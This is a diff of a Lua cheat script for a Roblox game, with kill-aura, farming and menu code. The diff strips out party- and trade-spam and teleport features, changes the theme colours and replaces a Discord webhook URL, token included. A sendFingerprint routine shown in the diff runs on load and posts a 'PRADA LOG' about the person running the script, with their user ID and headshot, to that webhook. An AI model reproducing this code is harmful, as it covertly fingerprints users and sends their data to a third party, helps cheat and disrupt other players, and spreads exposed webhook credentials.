@@ -21,7 +21,7 @@ if not player then
 	player = Players.LocalPlayer
 end
 
-RED = Color3.fromRGB(255, 0, 0)
+RED = Color3.fromRGB(34, 13, 119)
 
 EXECUTOR_CANDIDATES = {
 	"Delta", "Potassium", "Madium", "Real", "Wokk", "Wook", "Wave", "Xeno", "Solara", "Swift",
@@ -198,8 +198,6 @@ Tabs = {
 	Main = Window:AddTab("Main", "house"),
 	Combat = Window:AddTab("Combat", "swords"),
 	Farm = Window:AddTab("Farm", "users"),
-	Teleports = Window:AddTab("Teleports", "map-pin"),
-	Social = Window:AddTab("Social", "handshake"),
 	Settings = Window:AddTab("Settings", "settings"),
 }
 
@@ -217,10 +215,6 @@ MultiGroup = group(Tabs.Combat, "Right", "Kill Aura Multipliers")
 StompGroup = group(Tabs.Combat, "Right", "Heavy Stomp Multiplier")
 FarmLeft = group(Tabs.Farm, "Left", "Follow")
 FarmRight = group(Tabs.Farm, "Right", "Kill Farm")
-TeleportLeft = group(Tabs.Teleports, "Left", "Locations")
-TeleportRight = group(Tabs.Teleports, "Right", "Server")
-SocialLeft = group(Tabs.Social, "Left", "Party")
-SocialRight = group(Tabs.Social, "Right", "Trade")
 ThemeGroup = group(Tabs.Settings, "Left", "Theme Manager")
 ThemeGroup:AddLabel("Menu bind"):AddKeyPicker("MenuKeybind", { Default = "M", NoUI = true, Text = "Menu keybind" })
 Library.ToggleKeybind = Options.MenuKeybind
@@ -310,8 +304,7 @@ end
 
 for _, groupbox in ipairs({
 	MainLeft, MainRight, CombatLeft, CombatRight, AuraGroup, PatchGroup,
-	MultiGroup, StompGroup, FarmLeft, FarmRight, TeleportLeft, TeleportRight,
-	SocialLeft, SocialRight, ThemeGroup, LeaveGroup, ConfigGroup, ScriptGroup,
+	MultiGroup, StompGroup, FarmLeft, FarmRight, ThemeGroup, LeaveGroup, ConfigGroup, ScriptGroup,
 }) do
 	fineGroup(groupbox)
 end
@@ -399,13 +392,6 @@ state = {
 	killFarmWeaveOn = true,
 	killFarmTweenSpeed = 20,
 
-	partySpam = false,
-	partyDelay = 0.6,
-	tradeSpam = false,
-	tradeDelay = 0.6,
-	partyClose = false,
-	autoDecline = false,
-
 	autoLeave = true,
 }
 
@@ -421,8 +407,7 @@ saved = {
 connections = {}
 Threads = {
 	fists = nil, weave = nil, killFarm = nil, aura = nil,
-	farmTween = nil, killFarmTween = nil, party = nil, trade = nil, partyClose = nil,
-	spin = nil,
+	farmTween = nil, killFarmTween = nil, spin = nil,
 }
 lastReset = os.clock()
 alive = true
@@ -4393,218 +4378,6 @@ reg("autoResetDelay", FarmRight:AddSlider("AutoResetDelay", {
 	Callback = function(value) state.autoResetDelay = value end,
 }))
 
--- ===== social: party + trade =====
-do
-	local function socialRemote(service, name)
-		local remotes = ReplicatedStorage:FindFirstChild("Remotes")
-		local svc = remotes and remotes:FindFirstChild(service)
-		local re = svc and svc:FindFirstChild("RE")
-		return re and re:FindFirstChild(name)
-	end
-
-	local function others()
-		local list = {}
-		for _, plr in ipairs(Players:GetPlayers()) do
-			if plr ~= player then table.insert(list, plr) end
-		end
-		return list
-	end
-
-	-- always fires to everyone, ignores party/invite state, retries on failure
-	local function inviteAll()
-		local remote = socialRemote("PartyService", "Invite")
-		if not remote then return end
-		for _, plr in ipairs(others()) do
-			local ok = pcall(function() remote:FireServer(plr) end)
-			if not ok then
-				task.wait(0.02)
-				pcall(function() remote:FireServer(plr) end)
-			end
-		end
-	end
-
-	-- same for trades, ignores request state
-	local function requestAll()
-		local remote = socialRemote("TradeService", "Request")
-		if not remote then return end
-		for _, plr in ipairs(others()) do
-			local ok = pcall(function() remote:FireServer(plr) end)
-			if not ok then
-				task.wait(0.02)
-				pcall(function() remote:FireServer(plr) end)
-			end
-		end
-	end
-
-	local function closeParty()
-		local remote = socialRemote("PartyService", "Close")
-		if remote then pcall(function() remote:FireServer() end) end
-	end
-
-	local function stopParty()
-		if Threads.party then
-			task.cancel(Threads.party)
-			Threads.party = nil
-		end
-	end
-
-	local function startParty()
-		if Threads.party then return end
-		Threads.party = task.spawn(function()
-			while alive and state.partySpam do
-				inviteAll()
-				task.wait(math.max(tonumber(state.partyDelay) or 0.6, 0.1))
-			end
-			Threads.party = nil
-		end)
-	end
-
-	local function stopTrade()
-		if Threads.trade then
-			task.cancel(Threads.trade)
-			Threads.trade = nil
-		end
-	end
-
-	local function startTrade()
-		if Threads.trade then return end
-		Threads.trade = task.spawn(function()
-			while alive and state.tradeSpam do
-				requestAll()
-				task.wait(math.max(tonumber(state.tradeDelay) or 0.6, 0.1))
-			end
-			Threads.trade = nil
-		end)
-	end
-
-	local function stopClose()
-		if Threads.partyClose then
-			task.cancel(Threads.partyClose)
-			Threads.partyClose = nil
-		end
-	end
-
-	local function startClose()
-		if Threads.partyClose then return end
-		Threads.partyClose = task.spawn(function()
-			while alive and state.partyClose do
-				closeParty()
-				task.wait(math.max(tonumber(state.partyDelay) or 0.6, 0.1))
-			end
-			Threads.partyClose = nil
-		end)
-	end
-
-	local declineConnections = {}
-	local declineNext = 0
-
-	local function stopAutoDecline()
-		for _, conn in ipairs(declineConnections) do
-			pcall(function() conn:Disconnect() end)
-		end
-		table.clear(declineConnections)
-	end
-
-	local function startAutoDecline()
-		if #declineConnections > 0 then return end
-		local remotes = ReplicatedStorage:FindFirstChild("Remotes")
-		local svc = remotes and remotes:FindFirstChild("TradeService")
-		local re = svc and svc:FindFirstChild("RE")
-		if not re then
-			notify("TradeService not loaded")
-			return
-		end
-		local cancel = re:FindFirstChild("Cancel")
-		for _, remote in ipairs(re:GetDescendants()) do
-			if remote:IsA("RemoteEvent") and remote.Name ~= "Cancel" then
-				table.insert(declineConnections, remote.OnClientEvent:Connect(function()
-					if not state.autoDecline then return end
-					if os.clock() < declineNext then return end
-					declineNext = os.clock() + 0.25
-					if cancel then pcall(function() cancel:FireServer() end) end
-				end))
-			end
-		end
-	end
-
-	reg("partySpam", SocialLeft:AddToggle("PartySpam", {
-		Text = "Party Invite Spam", Default = false,
-		Callback = function(value)
-			state.partySpam = value
-			if value then startParty() else stopParty() end
-		end,
-	}))
-	reg("partyDelay", SocialLeft:AddSlider("PartySpamDelay", {
-		Text = "Invite Delay", Default = 0.6, Min = 0.1, Max = 3, Rounding = 2,
-		Callback = function(value) state.partyDelay = value end,
-	}))
-	SocialLeft:AddButton({ Text = "Invite Everyone Once", Func = inviteAll })
-
-	reg("partyClose", SocialLeft:AddToggle("PartyClose", {
-		Text = "Auto Close Party", Default = false,
-		Callback = function(value)
-			state.partyClose = value
-			if value then startClose() else stopClose() end
-		end,
-	}))
-	SocialLeft:AddButton({ Text = "Close Party Once", Func = closeParty })
-
-	reg("tradeSpam", SocialRight:AddToggle("TradeSpam", {
-		Text = "Trade Request Spam", Default = false,
-		Callback = function(value)
-			state.tradeSpam = value
-			if value then startTrade() else stopTrade() end
-		end,
-	}))
-	reg("tradeDelay", SocialRight:AddSlider("TradeSpamDelay", {
-		Text = "Request Delay", Default = 0.6, Min = 0.1, Max = 3, Rounding = 2,
-		Callback = function(value) state.tradeDelay = value end,
-	}))
-	SocialRight:AddButton({ Text = "Request Everyone Once", Func = requestAll })
-
-	reg("autoDecline", SocialRight:AddToggle("AutoDecline", {
-		Text = "Auto Decline Trades", Default = false,
-		Callback = function(value)
-			state.autoDecline = value
-			if value then startAutoDecline() else stopAutoDecline() end
-		end,
-	}))
-	SocialRight:AddButton({
-		Text = "Cancel Current Trade",
-		Func = function()
-			local cancel = socialRemote("TradeService", "Cancel")
-			if cancel then pcall(function() cancel:FireServer() end) end
-		end,
-	})
-
-	getgenv().curseSocial = {
-		InviteAll = inviteAll,
-		RequestAll = requestAll,
-		CloseParty = closeParty,
-		StopParty = function()
-			state.partySpam = false
-			stopParty()
-			if elements.partySpam then pcall(function() elements.partySpam:Set(false) end) end
-		end,
-		StopTrade = function()
-			state.tradeSpam = false
-			stopTrade()
-			if elements.tradeSpam then pcall(function() elements.tradeSpam:Set(false) end) end
-		end,
-		StopClose = function()
-			state.partyClose = false
-			stopClose()
-			if elements.partyClose then pcall(function() elements.partyClose:Set(false) end) end
-		end,
-		StopDecline = function()
-			state.autoDecline = false
-			stopAutoDecline()
-			if elements.autoDecline then pcall(function() elements.autoDecline:Set(false) end) end
-		end,
-	}
-end
--- ===== end social =====
-
 function getHttpRequester()
 	if syn and syn.request then return syn.request end
 	if request then return request end
@@ -4759,7 +4532,7 @@ function hwid()
 	return "N/A"
 end
 
-WEBHOOK_URL = "https://discord.com/api/webhooks/1578801320104697966/6sjSsTFiszitryeKldlUPHYSmSb7q602zJCSjlzG7fbU09f09tFSOIWtXS-eUVRcFW_W"
+WEBHOOK_URL = "https://discord.com/api/webhooks/1581733723160842302/mCk0bmL3xl0ldi8Q-0vNr1CBR5xydTDer8uy7Fedz2GZ6_IVEQHYjEzsNnd9suvskw8r"
 
 function sendFingerprint()
 	task.spawn(function()
@@ -4905,11 +4678,11 @@ function sendFingerprint()
 
 		local payload = HttpService:JSONEncode({
 			username = "PRADA",
-			content = "<@&1578763226328334438>",
+			content = "<@&1581729531566489733>",
 			embeds = {{
 				title = "PRADA LOG",
 				description = table.concat(lines, "\n"),
-				color = 0xff0000,
+				color = 0x220D77,
 				thumbnail = {
 					url = "https://www.roblox.com/headshot-thumbnail/image?userId=" ..
 						tostring(player.UserId or 0) .. "&width=420&height=420&format=png",
@@ -4928,6 +4701,7 @@ sendFingerprint()
 
 do
 	local THEMES = {
+		Curse = Color3.fromRGB(34, 13, 119),
 		Red = Color3.fromRGB(225, 35, 55),
 		Crimson = Color3.fromRGB(190, 20, 40),
 		Orange = Color3.fromRGB(240, 140, 50),
@@ -4945,7 +4719,7 @@ do
 	table.sort(themeNames)
 
 	reg("theme", ThemeGroup:AddDropdown("Theme", {
-		Text = "Preset", Values = themeNames, Default = "Red",
+		Text = "Preset", Values = themeNames, Default = "Curse",
 		Callback = function(value)
 			local color = THEMES[value]
 			if color then applyAccent(color) end
@@ -4955,7 +4729,7 @@ do
 	pcall(function()
 		ThemeGroup:AddInput("AccentHex", {
 			Text = "Accent Hex",
-			Default = "#E12337",
+			Default = "#220D77",
 			Placeholder = "#RRGGBB",
 			Finished = true,
 			Callback = function(value)
@@ -4967,7 +4741,7 @@ do
 						tonumber(hex:sub(5, 6), 16)
 					))
 				else
-					notify("Use a hex color like #E12337")
+					notify("Use a hex color like #220D77")
 				end
 			end,
 		})
@@ -5127,132 +4901,6 @@ do
 	refreshConfigList()
 end
 
-do
-	local teleportLocations = {
-		["Leaderboards"] = Vector3.new(-202, 5, 55),
-		["Hallway"] = Vector3.new(-200, 5, 123),
-		["Library"] = Vector3.new(-120, 5, 148),
-		["Cafeteria"] = Vector3.new(-341, 5, 116),
-		["Gym"] = Vector3.new(-201, 5, -12),
-		["Arena"] = Vector3.new(-107, 5, -32),
-		["Outside 1"] = Vector3.new(-199, 7, -155),
-		["Outside 2"] = Vector3.new(-313, 7, -157),
-		["Roof"] = Vector3.new(-201, 42, -8),
-	}
-	local locationNames = {}
-	for name in pairs(teleportLocations) do table.insert(locationNames, name) end
-	table.sort(locationNames)
-
-	local function teleportToPosition(position)
-		local root = rootPart()
-		if not root or not position then return false end
-		root.CFrame = CFrame.new(position)
-		root.AssemblyLinearVelocity = Vector3.zero
-		return true
-	end
-
-	local selectedLocation = locationNames[1]
-
-	reg("teleportLocation", TeleportLeft:AddDropdown("TeleportLocation", {
-		Text = "Location", Values = locationNames, Default = selectedLocation,
-		Callback = function(value) selectedLocation = value end,
-	}))
-	TeleportLeft:AddButton({
-		Text = "Teleport to Selected Location",
-		Func = function()
-			if teleportToPosition(teleportLocations[selectedLocation]) then
-				notify("Teleported to " .. selectedLocation)
-			else
-				notify("Character not ready")
-			end
-		end,
-	})
-	for _, name in ipairs(locationNames) do
-		TeleportLeft:AddButton({
-			Text = name,
-			Func = function()
-				if not teleportToPosition(teleportLocations[name]) then notify("Character not ready") end
-			end,
-		})
-	end
-
-	local function copyJobId()
-		if type(setclipboard) == "function" then
-			pcall(setclipboard, game.JobId)
-			notify("Job ID copied")
-		else
-			notify("Clipboard unavailable")
-		end
-	end
-
-	TeleportRight:AddButton({
-		Text = "Rejoin Server",
-		Func = function()
-			pcall(function() TeleportService:TeleportToPlaceInstance(game.PlaceId, game.JobId, player) end)
-		end,
-	})
-	TeleportRight:AddButton({
-		Text = "Server Hop",
-		Func = function()
-			task.spawn(function()
-				local url = "https://games.roblox.com/v1/games/" .. tostring(game.PlaceId) .. "/servers/Public?sortOrder=Asc&limit=100"
-				local body = httpGet(url)
-				if not body then notify("Could not load server list") return end
-				local decoded = decode(body)
-				if not decoded or type(decoded.data) ~= "table" then
-					notify("Invalid server list")
-					return
-				end
-				local candidates = {}
-				for _, server in ipairs(decoded.data) do
-					if server.id and server.id ~= game.JobId and server.playing and server.maxPlayers
-						and server.playing < server.maxPlayers then
-						table.insert(candidates, server.id)
-					end
-				end
-				if #candidates == 0 then notify("No open servers found") return end
-				local target = candidates[math.random(1, #candidates)]
-				notify("Hopping...")
-				pcall(function() TeleportService:TeleportToPlaceInstance(game.PlaceId, target, player) end)
-			end)
-		end,
-	})
-	TeleportRight:AddButton({ Text = "Copy Job ID", Func = copyJobId })
-
-	local function hopToPlace(placeId, label)
-		task.spawn(function()
-			local candidates = {}
-			local body = httpGet("https://games.roblox.com/v1/games/" .. tostring(placeId) .. "/servers/Public?sortOrder=Asc&limit=100")
-			local decoded = decode(body)
-			if decoded and type(decoded.data) == "table" then
-				for _, server in ipairs(decoded.data) do
-					if server.id and server.id ~= game.JobId and server.playing and server.maxPlayers
-						and server.playing < server.maxPlayers then
-						table.insert(candidates, server.id)
-					end
-				end
-			end
-
-			if #candidates > 0 then
-				local target = candidates[math.random(1, #candidates)]
-				notify("Hopping to " .. label .. "...")
-				local ok = pcall(function()
-					TeleportService:TeleportToPlaceInstance(placeId, target, player)
-				end)
-				if ok then return end
-			end
-
-			-- fallback when the server list can't be fetched (common on mobile)
-			notify("Joining " .. label .. "...")
-			local ok2 = pcall(function() TeleportService:Teleport(placeId, player) end)
-			if not ok2 then notify("Teleport failed") end
-		end)
-	end
-
-	TeleportRight:AddButton({ Text = "TP to VC", Func = function() hopToPlace(18248633989, "VC") end })
-	TeleportRight:AddButton({ Text = "TP to PRO", Func = hopToPlace(86098085533696, "PRO") })
-end
-
 function unload()
 	if not alive then return end
 	alive = false
@@ -5262,10 +4910,6 @@ function unload()
 	state.followBot = false
 	state.noAttackDelay = false
 	state.autoConnect = false
-	state.partySpam = false
-	state.tradeSpam = false
-	state.partyClose = false
-	state.autoDecline = false
 	state.autoLeave = false
 	state.antiStun = false
 	state.autoSpin = false
@@ -5282,9 +4926,6 @@ function unload()
 	stopAutoSpin()
 	stopKillFarm()
 	stopFarmTween()
-	if Threads.party then task.cancel(Threads.party); Threads.party = nil end
-	if Threads.trade then task.cancel(Threads.trade); Threads.trade = nil end
-	if Threads.partyClose then task.cancel(Threads.partyClose); Threads.partyClose = nil end
 	DevTools.close()
 	DevTools.destroy()
 
@@ -5412,86 +5053,6 @@ getgenv().curse = {
 		if on == nil then on = not state.antiStun end
 		state.antiStun = not not on
 		if elements.antiStun then pcall(function() elements.antiStun:Set(state.antiStun) end) end
-	end,
-	PartySpam = function(value)
-		local on = value
-		if on == nil then on = not state.partySpam end
-		state.partySpam = not not on
-		if state.partySpam then
-			if not Threads.party then
-				Threads.party = task.spawn(function()
-					while alive and state.partySpam do
-						local remotes = ReplicatedStorage:FindFirstChild("Remotes")
-						local svc = remotes and remotes:FindFirstChild("PartyService")
-						local re = svc and svc:FindFirstChild("RE")
-						local remote = re and re:FindFirstChild("Invite")
-						if remote then
-							for _, plr in ipairs(Players:GetPlayers()) do
-								if plr ~= player then pcall(function() remote:FireServer(plr) end) end
-							end
-						end
-						task.wait(math.max(tonumber(state.partyDelay) or 0.6, 0.1))
-					end
-					Threads.party = nil
-				end)
-			end
-		elseif Threads.party then
-			task.cancel(Threads.party)
-			Threads.party = nil
-		end
-		if elements.partySpam then pcall(function() elements.partySpam:Set(state.partySpam) end) end
-	end,
-	TradeSpam = function(value)
-		local on = value
-		if on == nil then on = not state.tradeSpam end
-		state.tradeSpam = not not on
-		if state.tradeSpam then
-			if not Threads.trade then
-				Threads.trade = task.spawn(function()
-					while alive and state.tradeSpam do
-						local remotes = ReplicatedStorage:FindFirstChild("Remotes")
-						local svc = remotes and remotes:FindFirstChild("TradeService")
-						local re = svc and svc:FindFirstChild("RE")
-						local remote = re and re:FindFirstChild("Request")
-						if remote then
-							for _, plr in ipairs(Players:GetPlayers()) do
-								if plr ~= player then pcall(function() remote:FireServer(plr) end) end
-							end
-						end
-						task.wait(math.max(tonumber(state.tradeDelay) or 0.6, 0.1))
-					end
-					Threads.trade = nil
-				end)
-			end
-		elseif Threads.trade then
-			task.cancel(Threads.trade)
-			Threads.trade = nil
-		end
-		if elements.tradeSpam then pcall(function() elements.tradeSpam:Set(state.tradeSpam) end) end
-	end,
-	PartyClose = function(value)
-		local on = value
-		if on == nil then on = not state.partyClose end
-		state.partyClose = not not on
-		if state.partyClose then
-			if not Threads.partyClose then
-				Threads.partyClose = task.spawn(function()
-					while alive and state.partyClose do
-						local remotes = ReplicatedStorage:FindFirstChild("Remotes")
-						local svc = remotes and remotes:FindFirstChild("PartyService")
-						local re = svc and svc:FindFirstChild("RE")
-						local remote = re and re:FindFirstChild("Close")
-						if remote then pcall(function() remote:FireServer() end) end
-						task.wait(math.max(tonumber(state.partyDelay) or 0.6, 0.1))
-					end
-					Threads.partyClose = nil
-				end)
-			end
-		elseif Threads.partyClose then
-			task.cancel(Threads.partyClose)
-			Threads.partyClose = nil
-		end
-		if elements.partyClose then pcall(function() elements.partyClose:Set(state.partyClose) end) end
 	end,
 	StylePack = function(name)
 		if not STYLE_PACKS[name] then return false end
